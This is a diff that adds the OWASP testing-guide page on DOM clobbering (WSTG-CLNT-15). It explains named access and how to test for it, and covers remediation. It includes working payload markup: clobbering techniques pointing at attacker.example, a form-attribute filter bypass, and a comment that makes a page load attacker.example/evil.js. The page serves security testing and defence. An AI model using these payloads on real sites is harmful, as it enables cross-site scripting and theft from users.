@@ -1,0 +1,175 @@
+<meta charset=utf-8><meta name=viewport content='width=device-width'><meta name=color-scheme content='light dark'><meta http-equiv=Content-Security-Policy content="script-src 'none'"><style>body{font:16px/1.6 system-ui;max-width:52rem;margin:auto;padding:1rem}pre{overflow:auto}table{border-collapse:collapse}td,th{border:1px solid #888;padding:4px}</style><h1 id="dom-clobbering">DOM Clobbering</h1>
+<table>
+<thead>
+<tr>
+<th>ID</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>WSTG-CLNT-15</td>
+</tr>
+</tbody>
+</table>
+<h2 id="summary">Summary</h2>
+<p>Browsers expose some HTML elements as properties of JavaScript objects, a legacy feature known as named access:</p>
+<ul>
+<li>Every element with an <code>id</code> attribute becomes a property of the global <code>window</code> object. The <code>name</code> attribute of <code>embed</code>, <code>form</code>, <code>img</code>, and <code>object</code> elements does the same.</li>
+<li>The <code>name</code> attribute of <code>embed</code>, <code>form</code>, <code>iframe</code>, <code>img</code>, and <code>object</code> elements creates a property on the <code>document</code> object. Unlike the <code>window</code> properties, these named properties take precedence over the built-in properties of <code>document</code>.</li>
+<li>The controls inside a <code>form</code> element, such as <code>input</code>, are exposed as properties of that form by their <code>id</code> or <code>name</code>, and also take precedence over the built-in properties of the form.</li>
+</ul>
+<p>For example, the markup <code>&lt;a id="config"&gt;&lt;/a&gt;</code> makes <code>window.config</code> refer to that anchor element, even though no script ever defined a <code>config</code> variable. The <a href="https://html.spec.whatwg.org/multipage/nav-history-apis.html#named-access-on-the-window-object">HTML specification</a> itself warns that relying on this behavior leads to brittle code.</p>
+<p>DOM clobbering is an attack that abuses named access. The attacker injects markup with chosen <code>id</code> or <code>name</code> values so that a variable or property the application's JavaScript reads now refers to an attacker-controlled element instead of the expected value, or instead of being undefined. This is possible when the application:</p>
+<ul>
+<li>Allows users to supply HTML, such as comments, profile descriptions, rich text editors, or Markdown renderers, and keeps the <code>id</code> and <code>name</code> attributes. Many HTML sanitizers allow these attributes by default because they cannot execute code on their own.</li>
+<li>Contains scripts that read a global variable or a <code>document</code> or form property that may not be defined, and use it in a security-sensitive operation.</li>
+</ul>
+<p>Since the attack only needs HTML, it works in places where script injection is blocked. Depending on how the clobbered value is used, the impact includes:</p>
+<ul>
+<li><a href="01.3-DOM-based_Cross_Site_Scripting.html">Cross-site scripting (XSS)</a>, for example when the value becomes the <code>src</code> of a script.</li>
+<li>An <a href="04-Client-side_URL_Redirect.html">open redirect</a> when the value is assigned to <code>location</code>.</li>
+<li>Bypassing client-side security checks, such as <code>if (window.isAdmin)</code>.</li>
+<li>Bypassing client-side HTML filters by breaking the properties they rely on, such as <code>attributes</code>.</li>
+<li>Bypassing a Content Security Policy that uses <code>strict-dynamic</code>, when a trusted script loads a URL taken from a clobbered value, as described in <a href="https://portswigger.net/research/bypassing-csp-via-dom-clobbering">Bypassing CSP via DOM Clobbering</a>.</li>
+</ul>
+<p>A known example is the XSS in Gmail's dynamic email feature (AMP4Email) <a href="https://research.securitum.com/xss-in-amp4email-dom-clobbering/">reported by Michał Bentkowski in 2019</a>, which used DOM clobbering to get around the feature's XSS protections.</p>
+<p>DOM clobbering only affects references that the application has not defined itself. A global declared with <code>var</code> or <code>function</code> takes precedence over an element with the same <code>id</code>, both as a variable and as a property of <code>window</code>. A variable declared with <code>let</code> or <code>const</code> is not a property of <code>window</code>: code that refers to it by name gets the declared value, but <code>window.x</code> still returns the element.</p>
+<h2 id="test-objectives">Test Objectives</h2>
+<ul>
+<li>Identify injection points where user-supplied HTML keeps its <code>id</code> or <code>name</code> attributes.</li>
+<li>Identify scripts that read global variables, <code>document</code> properties, or form properties that may be undefined, and pass them to sensitive operations.</li>
+<li>Assess whether clobbering those references changes the behavior of the application.</li>
+</ul>
+<h2 id="how-to-test">How to Test</h2>
+<h3 id="black-box-testing">Black-Box Testing</h3>
+<h4 id="identify-injection-points-that-keep-the-id-and-name-attributes">Identify Injection Points That Keep the <code>id</code> and <code>name</code> Attributes</h4>
+<p>Find every place where user input is rendered as HTML, as described in <a href="03-HTML_Injection.html">HTML Injection</a>. For each injection point, submit a harmless probe with a unique value:</p>
+<pre><code class="language-html">&lt;a id=&quot;wstgprobe&quot; name=&quot;wstgprobe&quot; href=&quot;https://example.com/wstgprobe&quot;&gt;probe&lt;/a&gt;
+&lt;img name=&quot;wstgprobe2&quot; src=&quot;https://example.com/wstgprobe2.png&quot;&gt;
+</code></pre>
+<p>Then open the page where the input is rendered and check the result in the browser developer tools:</p>
+<ul>
+<li>In the Elements panel, check which attributes survived sanitization.</li>
+<li>In the Console, evaluate <code>window.wstgprobe</code> and <code>document.wstgprobe2</code>. If either returns an element instead of <code>undefined</code>, the injection point can clobber references.</li>
+</ul>
+<p>Sanitizers may remove specific values while keeping the attribute. For example, <a href="https://github.com/cure53/DOMPurify">DOMPurify</a> removes <code>id</code> and <code>name</code> values that clash with built-in <code>document</code> or form properties, such as <code>cookie</code> or <code>action</code>, but keeps values such as <code>config</code>. Since the result depends on the value, also test the names that the application actually reads, as described in the next section.</p>
+<h4 id="identify-clobberable-references">Identify Clobberable References</h4>
+<p>Review the JavaScript loaded by the page, using the Sources panel of the developer tools to format minified code. Look for references that may be undefined, especially in the following patterns:</p>
+<ul>
+<li>Default values taken from a global, such as <code>const config = window.config || {};</code></li>
+<li>Checks that only test whether a global exists, such as <code>if (window.isAdmin)</code> or <code>if (typeof debugMode !== "undefined")</code>. An element is truthy and its type is <code>"object"</code>, so both checks pass once the global is clobbered.</li>
+<li>Properties read from <code>document</code> by name, such as <code>document.settings</code>.</li>
+<li>Code that reads built-in properties of a form or element that may contain user markup, such as <code>form.action</code> or <code>element.attributes</code>.</li>
+</ul>
+<p>Then follow each candidate to its sink. Sinks of interest include the <code>src</code> of <code>script</code> or <code>iframe</code> elements, assignments to <code>location</code>, <code>href</code> attributes, <code>innerHTML</code>, and functions that execute strings such as <code>eval()</code> or <code>setTimeout()</code>. The DOM clobbering mode of <a href="https://portswigger.net/burp/documentation/desktop/tools/dom-invader/dom-clobbering">DOM Invader</a> can automate the search for clobberable references that reach a sink.</p>
+<h4 id="clobbering-techniques">Clobbering Techniques</h4>
+<p>Once a reference and an injection point are known, choose the markup that gives the reference the value the attack needs.</p>
+<table>
+<thead>
+<tr>
+<th>Technique</th>
+<th>Example markup</th>
+<th>Result</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>Single global</td>
+<td><code>&lt;a id="x"&gt;</code></td>
+<td><code>window.x</code> is the anchor element.</td>
+</tr>
+<tr>
+<td>Controlled string value</td>
+<td><code>&lt;a id="x" href="https://attacker.example/"&gt;</code> or <code>&lt;area id="x" href="https://attacker.example/"&gt;</code></td>
+<td><code>String(window.x)</code> returns the <code>href</code> value.</td>
+</tr>
+<tr>
+<td>Second-level property</td>
+<td><code>&lt;a id="x"&gt;&lt;a id="x" name="y" href="https://attacker.example/"&gt;</code></td>
+<td><code>window.x</code> is an <code>HTMLCollection</code> and <code>String(window.x.y)</code> returns the <code>href</code> value.</td>
+</tr>
+<tr>
+<td>Nested frame</td>
+<td><code>&lt;iframe name="x" srcdoc="&lt;a id='y' href='https://attacker.example/'&gt;&lt;/a&gt;"&gt;</code></td>
+<td><code>window.x</code> is the window of the frame and, once the frame has loaded, <code>String(window.x.y)</code> returns the <code>href</code> value.</td>
+</tr>
+<tr>
+<td>Form controls</td>
+<td><code>&lt;form id="x"&gt;&lt;input id="y"&gt;</code></td>
+<td><code>window.x.y</code> is the input element.</td>
+</tr>
+<tr>
+<td>Built-in <code>document</code> property</td>
+<td><code>&lt;img name="cookie"&gt;</code></td>
+<td><code>document.cookie</code> returns the image element instead of the cookies.</td>
+</tr>
+<tr>
+<td>Built-in form property</td>
+<td><code>&lt;form id="x"&gt;&lt;input id="attributes"&gt;</code></td>
+<td><code>window.x.attributes</code> returns the input element instead of the list of attributes.</td>
+</tr>
+</tbody>
+</table>
+<p>Some details of these techniques matter when choosing a payload:</p>
+<ul>
+<li>Most elements convert to a string such as <code>[object HTMLInputElement]</code>. An <code>a</code> or <code>area</code> element converts to the value of its <code>href</code> attribute instead, which makes these elements the usual choice when the reference is used as a string, for example as a URL. This includes <code>javascript:</code> URLs.</li>
+<li>When two or more elements share the same <code>id</code>, the global refers to an <code>HTMLCollection</code>. The <code>name</code> attribute of an element in the collection then becomes a property of the collection, which allows controlling a property one level deeper.</li>
+<li>The nested frame technique only works if the sanitizer allows <code>iframe</code> elements with the <code>srcdoc</code> attribute. The frame loads asynchronously, so <code>window.x.y</code> is still <code>undefined</code> when a script reads it right away; the technique works when the reference is read after the frame has loaded, for example in an event handler or a timer.</li>
+<li>Clobbering a built-in property of a form can break filters that inspect it. For example, a filter that removes event handlers by looping over <code>form.attributes</code> skips the <code>onclick</code> attribute of <code>&lt;form onclick="alert(1)"&gt;&lt;input id="attributes"&gt;</code>, because <code>attributes</code> is now an input element without a <code>length</code>.</li>
+</ul>
+<h4 id="example-clobbering-a-script-url">Example: Clobbering a Script URL</h4>
+<p>Consider a page that renders user comments after sanitizing them with DOMPurify in its default configuration, and that loads an optional script with the following code:</p>
+<pre><code class="language-javascript">const config = window.config || {};
+const script = document.createElement(&quot;script&quot;);
+script.src = config.url || &quot;/static/default.js&quot;;
+document.body.appendChild(script);
+</code></pre>
+<p>The application never defines <code>window.config</code>, so it normally loads <code>/static/default.js</code>. An attacker posts the following comment:</p>
+<pre><code class="language-html">&lt;a id=&quot;config&quot;&gt;&lt;/a&gt;&lt;a id=&quot;config&quot; name=&quot;url&quot; href=&quot;https://attacker.example/evil.js&quot;&gt;&lt;/a&gt;
+</code></pre>
+<p>The sanitizer keeps the comment unchanged, since it only contains anchor elements with <code>id</code>, <code>name</code>, and <code>href</code> attributes. On the page where the comment is shown:</p>
+<ol>
+<li>The two elements share the <code>id</code> <code>config</code>, so <code>window.config</code> is an <code>HTMLCollection</code>.</li>
+<li><code>config.url</code> is the anchor with <code>name="url"</code>.</li>
+<li>Assigning it to <code>script.src</code> converts the anchor to a string, which is its <code>href</code> value.</li>
+<li>The browser loads and runs <code>https://attacker.example/evil.js</code> in the context of the application.</li>
+</ol>
+<p>\
+<em>Figure 15.15-1: DOM Clobbering Attack Flow</em></p>
+<p>To demonstrate the issue without running external code, evaluate <code>window.config</code>, <code>config.url</code>, and <code>String(config.url)</code> in the browser console after the comment is rendered. The last one returns the attacker's URL instead of <code>undefined</code>. In the following example, the page has already tried to load the script from the attacker's domain.</p>
+<p>\
+<em>Figure 15.15-2: Clobbered Value in the Browser Console</em></p>
+<h3 id="gray-box-testing">Gray-Box Testing</h3>
+<p>With access to the client-side source code and the sanitizer configuration, check that:</p>
+<ul>
+<li>Code that runs on pages with user-supplied HTML declares its variables explicitly and refers to them directly, rather than reading them as properties of <code>window</code> or <code>document</code>.</li>
+<li>Values read from <code>window</code>, <code>document</code>, or a form are validated before use, for example with <code>typeof value === "string"</code> or <code>instanceof</code>, rather than only checked for existence.</li>
+<li>The sanitizer configuration does not allow <code>id</code> and <code>name</code> attributes in user content unless they are needed. If they are needed, check whether the sanitizer isolates them, for example with the <code>SANITIZE_NAMED_PROPS</code> option of DOMPurify, which adds the prefix <code>user-content-</code> to these values. Also check that DOMPurify's <code>SANITIZE_DOM</code> option, which is enabled by default, has not been turned off.</li>
+<li>Custom or client-side HTML filters do not rely on properties such as <code>attributes</code>, <code>childNodes</code>, or <code>nodeName</code> without checking that they have not been clobbered.</li>
+</ul>
+<h2 id="remediation">Remediation</h2>
+<ul>
+<li>Declare variables explicitly and refer to them directly instead of reading undefined globals, and avoid patterns such as <code>window.x || {}</code>.</li>
+<li>Validate the type of values read from the DOM before passing them to a sink.</li>
+<li>Sanitize user-supplied HTML with a library that protects against DOM clobbering, and isolate user-supplied <code>id</code> and <code>name</code> values from the application's own names.</li>
+</ul>
+<p>See the <a href="https://cheatsheetseries.owasp.org/cheatsheets/DOM_Clobbering_Prevention_Cheat_Sheet.html">DOM Clobbering Prevention Cheat Sheet</a> for details.</p>
+<h2 id="tools">Tools</h2>
+<ul>
+<li><a href="https://portswigger.net/burp/documentation/desktop/tools/dom-invader/dom-clobbering">Burp Suite - DOM Invader</a></li>
+<li>Browser developer tools (Elements, Sources, and Console panels)</li>
+</ul>
+<h2 id="references">References</h2>
+<h3 id="owasp-resources">OWASP Resources</h3>
+<ul>
+<li><a href="https://cheatsheetseries.owasp.org/cheatsheets/DOM_Clobbering_Prevention_Cheat_Sheet.html">DOM Clobbering Prevention Cheat Sheet</a></li>
+</ul>
+<h3 id="whitepapers-and-articles">Whitepapers and Articles</h3>
+<ul>
+<li><a href="https://portswigger.net/web-security/dom-based/dom-clobbering">PortSwigger Web Security Academy: DOM Clobbering</a></li>
+<li><a href="https://portswigger.net/research/bypassing-csp-via-dom-clobbering">Gareth Heyes: Bypassing CSP via DOM Clobbering</a></li>
+<li><a href="https://research.securitum.com/xss-in-amp4email-dom-clobbering/">Michał Bentkowski: XSS in AMP4Email via DOM Clobbering</a></li>
+<li><a href="https://html.spec.whatwg.org/multipage/nav-history-apis.html#named-access-on-the-window-object">HTML Living Standard: Named Access on the Window Object</a></li>
+<li><a href="https://html.spec.whatwg.org/multipage/dom.html#dom-document-nameditem">HTML Living Standard: Document Named Properties</a></li>
+<li><a href="https://github.com/cure53/DOMPurify">DOMPurify</a></li>
+</ul><hr><small>From github.com/OWASP/wstg, CC BY-SA 4.0. Converted to HTML; images removed.</small>
